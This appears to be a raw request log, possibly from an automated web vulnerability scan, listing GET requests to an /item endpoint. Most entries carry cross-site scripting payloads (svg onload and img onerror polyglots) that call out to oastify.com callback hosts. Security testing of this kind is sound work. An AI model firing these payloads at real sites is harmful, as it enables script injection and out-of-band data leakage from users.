+{"t0": 1796973033.782, "t1": 1796973033.786, "m": "GET", "raw": "/item?q=abc&'\"><svg/onload=fetch`//kbz0udryy4jvuh5iy3raiqn0orukia62wqqdg15\\.oastify.com`>=1 ", "slept": 0.0}
+{"t0": 1796973033.81, "t1": 1796973033.813, "m": "GET", "raw": "/item?q=abc&javascript:/*</script><img/onerror='-/\"/-/ onmouseover=1/-/[`*/[]/[(new(Image)).src=(/;/+/zjmf2szd6jra2wdx6izpq5vfw62zqpeh55zspgeX;.oastify.com/).replace(/.;/g,[])]//'src=>=1 ", "slept": 0.0}
+{"t0": 1796973033.825, "t1": 1796973033.826, "m": "GET", "raw": "/item?q=abc ", "slept": 0.0}
+{"t0": 1796973033.845, "t1": 1796973033.845, "m": "GET", "raw": "/item?q=abc ", "slept": 0.0}
+{"t0": 1796973033.866, "t1": 1796973033.868, "m": "GET", "raw": "/'\"><svg/onload=fetch`//929pl2inptakl6w7psiz9fepfgl99zxrnfe71xpm\\.oastify.com`>?q=abc ", "slept": 0.0}
+{"t0": 1796973033.894, "t1": 1796973033.896, "m": "GET", "raw": "/javascript:/*</script><img/onerror='-/\"/-/ onmouseover=1/-/[`*/[]/[(new(Image)).src=(/;/+/m2p2lfi0p6axljwkp5ic9se2ftlm9cx4osfk2aqzX;.oastify.com/).replace(/.;/g,[])]//'src=>?q=abc ", "slept": 0.0}
